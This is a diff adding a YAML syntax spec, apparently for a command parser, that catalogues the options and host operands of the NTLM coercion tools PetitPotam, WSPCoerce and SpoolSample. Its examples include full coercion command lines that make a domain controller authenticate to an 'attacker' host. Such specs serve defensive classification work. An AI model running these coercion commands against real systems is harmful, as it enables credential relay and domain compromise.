@@ -1,0 +1,27 @@
+names: [petitpotam.py, petitpotam, wspcoerce, spoolsample]
+# the coercion tools whose two operands are hosts: the listener and the machine made to authenticate to it
+syntax: words
+options:
+  "-u": {kind: credential, part: user}
+  "--username": {kind: credential, part: user}
+  "-p": {kind: credential}
+  "--password": {kind: credential}
+  "-hashes": {kind: credential, part: hash}
+  "-d": {kind: setting}
+  "--domain": {kind: setting}
+  "-dc-ip": {kind: host, forms: [bare]}
+  "-target-ip": {kind: host, forms: [bare]}
+  "-pipe": {kind: setting}
+  "-target-file": {kind: file, role: list}
+  "-port": {kind: setting}
+  "-timeout": {kind: setting}
+operands:
+  - {kind: host, forms: [bare], repeat: true}
+examples:
+  - line: "PetitPotam.py -u evil.io --username evil.io -p evil.io --password evil.io -hashes evil.io -dc-ip 192.0.2.10 attacker dc01"
+    contacts: ["192.0.2.10", attacker, dc01]
+    mentions: [evil.io]
+  - line: "WSPCoerce.exe labsw1 192.0.2.9"
+    contacts: [labsw1, "192.0.2.9"]
+  - line: "SpoolSample.exe dc01 ws02"
+    contacts: [dc01, ws02]
